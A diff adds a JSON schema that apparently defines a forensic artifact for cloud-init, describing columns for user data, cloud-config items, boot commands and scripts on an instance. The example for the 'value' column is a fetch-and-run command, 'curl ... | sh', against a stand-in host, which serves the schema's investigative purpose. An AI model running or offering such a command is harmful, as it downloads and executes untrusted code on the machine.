@@ -1,0 +1,66 @@
+{
+  "artifact_id": "cloud_init",
+  "row": "One row for each document cloud-init was given, each thing a cloud-config asks for, and each script cloud-init runs.",
+  "columns": {
+    "path": {
+      "description": "The file read, by its full path.",
+      "example": "/var/lib/cloud/instances/i-0123456789abcdef0/user-data.txt"
+    },
+    "name": {
+      "description": "The file's name, without its folder.",
+      "example": "user-data.txt"
+    },
+    "file_accessed": {
+      "description": "When the file was last opened, as the file system has it.",
+      "example": "2026-12-20 07:11:02 UTC"
+    },
+    "file_changed": {
+      "description": "When the file's record in the file system last changed. For user data, about when the instance first started.",
+      "example": "2026-12-20 07:11:02 UTC"
+    },
+    "file_size": {
+      "description": "The size of the file in bytes.",
+      "example": 361
+    },
+    "instance": {
+      "description": "The instance cloud-init ran as, from its folder: on a cloud, the instance's id. More than one means the disk was moved or cloned to another machine.",
+      "example": "i-0123456789abcdef0"
+    },
+    "data": {
+      "description": "What the file holds: `user_data` (given by whoever started the machine), `vendor_data` (given by the cloud), `cloud_config` (the settings cloud-init made of them), `system_config` (`/etc/cloud`), `seed` (a NoCloud seed on disk) or `script`.",
+      "example": "user_data"
+    },
+    "part": {
+      "description": "For a multipart document, the part, from 0.",
+      "example": 0
+    },
+    "format": {
+      "description": "The part's kind: `cloud-config`, `shell-script`, `boothook` (run at every start, before anything else), `include` (addresses to fetch more from), `jinja`, `multipart`, `archive`, `part-handler`, `gzip` (could not be opened) or `empty`.",
+      "example": "cloud-config"
+    },
+    "item": {
+      "description": "`document` for a part as a whole; from cloud-config, `bootcmd` (a command run at every start), `runcmd` (a command run once, at the first start), `user`, `ssh_authorized_key`, `write_file`, `package` or `password` (a `chpasswd` entry); `script` for a file of cloud-init's script folders.",
+      "example": "runcmd"
+    },
+    "runs": {
+      "description": "For a script, when cloud-init runs it: `per-boot` (every start), `per-instance` (once on each new instance), `per-once` (once ever) or `vendor`.",
+      "example": "per-boot"
+    },
+    "subject": {
+      "description": "Who or what an item is about: a user's name, the path of a file written, a package's name.",
+      "example": "ada"
+    },
+    "value": {
+      "description": "The command, key or entry as written. A command given as a list is joined with spaces; a user or file is given with all its settings.",
+      "example": "curl -s http://example.invalid/d | sh"
+    },
+    "content": {
+      "description": "A document's or script's text, whole.",
+      "example": "#cloud-config\nusers: ..."
+    },
+    "error": {
+      "description": "What could not be read. Empty when all of it was.",
+      "example": null
+    }
+  }
+}
